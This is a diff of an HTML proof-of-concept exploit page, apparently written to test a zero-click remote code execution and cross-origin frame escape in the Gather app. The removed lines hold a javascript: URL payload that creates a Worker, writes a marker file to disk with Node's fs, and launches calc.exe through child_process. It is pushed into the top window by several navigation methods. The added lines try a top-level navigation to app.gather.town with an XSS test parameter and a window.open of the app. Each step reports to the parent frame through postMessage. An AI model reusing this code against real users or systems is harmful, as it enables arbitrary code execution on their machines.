@@ -1,11 +1,7 @@
-<!doctype html><html><body style="background:#111;color:#0f0;font:14px monospace"><pre id="log">loading...</pre><script>
+<!doctype html><html><body style="background:#111;color:#0f0;font:13px monospace"><pre id="log"></pre><script>
 var L=document.getElementById('log');function log(m){L.textContent+=m+'\n';try{parent.postMessage({gatherDiag:m},'*')}catch(e){}}
-log('script running origin='+location.origin);
-log('top===window? '+(top===window)+' parent===window? '+(parent===window));
-var payload='(function(){try{var w=new Worker(URL.createObjectURL(new Blob(["require(\'fs\').writeFileSync(\'C:/Users/Public/gather_delivery_proof.txt\',\'GATHER_DELIVERY_0CLICK_RCE_OK\');require(\'child_process\').exec(\'calc.exe\');postMessage(\'done\')"],{type:"application/javascript"})));w.onmessage=function(e){window.__deliv=e.data};window.__delivStarted=1}catch(e){window.__delivErr=e.message}})()';
-var js='javascript:'+encodeURIComponent(payload);
-try{log('try top.location.href');top.location.href=js;}catch(e){log('top.href ERR '+e.message)}
-setTimeout(function(){try{log('try top.location.replace');top.location.replace(js);}catch(e){log('replace ERR '+e.message)}},300);
-setTimeout(function(){try{log('try window.top.location.assign');window.top.location.assign(js);}catch(e){log('assign ERR '+e.message)}},600);
-setTimeout(function(){log('final topOrigin='+top.location.origin)},1200);
+log('origin='+location.origin+' top===win? '+(top===window));
+// 1) https top-nav to app origin (unsandboxed cross-origin iframe may navigate top to https)
+try{log('try https top-nav');top.location.href='https://app.gather.town/app/?gatherxss=1';}catch(e){log('httpsTop ERR '+e.message.slice(0,90))}
+setTimeout(function(){try{log('try window.open app');var w=window.open('https://app.gather.town/app/','_blank');log('open '+(w?'ok':'blocked'))}catch(e){log('open ERR '+e.message.slice(0,90))}},400);
 </script></body></html>
